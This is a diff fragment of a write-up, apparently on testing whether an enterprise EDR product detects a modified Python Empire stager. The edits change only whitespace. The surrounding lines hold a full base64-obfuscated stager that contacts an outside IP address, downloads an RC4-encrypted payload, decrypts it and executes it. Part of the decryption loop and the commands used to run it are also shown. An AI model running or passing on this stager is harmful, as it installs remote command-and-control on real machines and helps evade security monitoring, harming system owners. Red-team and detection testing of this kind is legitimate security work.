@@ -17,7 +17,8 @@ Enterprise EDR Solution 1 still detected after a small change in the python Empi
 
 
 `import sys,base64,warnings;warnings.filterwarnings('ignore');exec(base64.b64decode('aW1wb3J0IHN5czsKaW1wb3J0IHVybGxpYi5yZXF1ZXN0OwpVQT0nTW96aWxsYS81LjAgKFdpbmRvd3MgTlQgNi4xOyBXT1c2NDsgVHJpZGVudC83LjA7IHJ2OjExLjApIGxpa2UgR2Vja28nO3NlcnZlcj0naHR0cDovLzM0LjIyNy4xNDIuMjIyOjQ0Myc7dD0nL2xvZ2luL3Byb2Nlc3MucGhwJzsKcmVxPXVybGxpYi5yZXF1ZXN0LlJlcXVlc3Qoc2VydmVyK3QpOwpwcm94eSA9IHVybGxpYi5yZXF1ZXN0LlByb3h5SGFuZGxlcigpOwpvID0gdXJsbGliLnJlcXVlc3QuYnVpbGRfb3BlbmVyKHByb3h5KTsKby5hZGRoZWFkZXJzPVsoJ1VzZXItQWdlbnQnLFVBKSwgKCJDb29raWUiLCAic2Vzc2lvbj0wODZVeFpWMU5TWTVYUkJHRU9YajgrbmVLbzA9IildOwp1cmxsaWIucmVxdWVzdC5pbnN0YWxsX29wZW5lcihvKTsKYT11cmxsaWIucmVxdWVzdC51cmxvcGVuKHJlcSkucmVhZCgpOwpJVj1hWzA6NF07CmRhdGE9YVs0Ol07CmtleT1JVisnVXllOn5manhWc2wjKyw9LzdQd0VbQDE1a09NYzJKYjsnLmVuY29kZSgnVVRGLTgnKTsKUyxqLG91dD1saXN0KHJhbmdlKDI1NikpLDAsW107CmZvciBpIGluIGxpc3QocmFuZ2UoMjU2KSk6CiAgICBqPShqK1NbaV0ra2V5W2klbGVuKGtleSldKSUyNTY7CiAgICBTW2ldLFNbal09U1tqXSxTW2ldOwppPWo9MDsKZm9yIGNoYXIgaW4gZGF0YToKICAgIGk9KGkrMSklMjU2OwogICAgaj0oaitTW2ldKSUyNTY7CiAgICBTW2ldLFNbal09U1tqXSxTW2ldOwogICAgb3V0LmFwcGVuZChjaHIoY2hhcl5TWyhTW2ldK1Nbal0pJTI1Nl0pKTsKZXhlYygnJy5qb2luKG91dCkpOw=='));`
-  And ran it with python 
+  
+And ran it with python 
 
 `python e.py`
 
@@ -50,6 +51,7 @@ for char in data:
     S[i],S[j]=S[j],S[i];
     out.append(chr(char^S[(S[i]+S[j])%256]));
 exec(''.join(out));%`
+
 Ran it with:
 
 `python decoded.py`
